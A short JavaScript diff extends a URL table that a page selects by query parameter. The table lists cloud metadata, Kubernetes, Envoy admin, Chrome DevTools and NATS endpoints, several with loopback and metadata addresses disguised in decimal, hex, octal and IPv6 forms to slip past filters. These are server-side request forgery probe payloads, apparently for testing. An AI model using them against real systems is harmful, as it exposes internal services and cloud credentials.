@@ -15,7 +15,22 @@ const targets = Object.freeze({
   h: "http://169.254.169.254/latest/dynamic/instance-identity/document",
   i: "http://169.254.170.2/v2/metadata",
   j: "http://10.96.0.1/version",
-  k: "http://10.68.15.227:8222/varz"
+  k: "http://10.68.15.227:8222/varz",
+  l: "http://2130706433:15000/server_info",
+  m: "http://0x7f000001:15000/server_info",
+  n: "http://017700000001:15000/server_info",
+  o: "http://127.1:15000/server_info",
+  p: "http://[::ffff:127.0.0.1]:15000/server_info",
+  q: "http://0.0.0.0:15000/server_info",
+  r: "http://localhost.:15000/server_info",
+  s: "http://localhost:15000/server_info",
+  t: "http://2130706433:9222/json/version",
+  u: "http://localhost:9222/json/version",
+  v: "http://2852039166/latest/dynamic/instance-identity/document",
+  w: "http://0xA9FEA9FE/latest/dynamic/instance-identity/document",
+  x: "http://[fd00:ec2::254]/latest/dynamic/instance-identity/document",
+  y: "http://metadata.google.internal/computeMetadata/v1/",
+  z: "http://kubernetes.default.svc/version"
 });
 const key = new URLSearchParams(location.search).get("p");
 const target = targets[key];
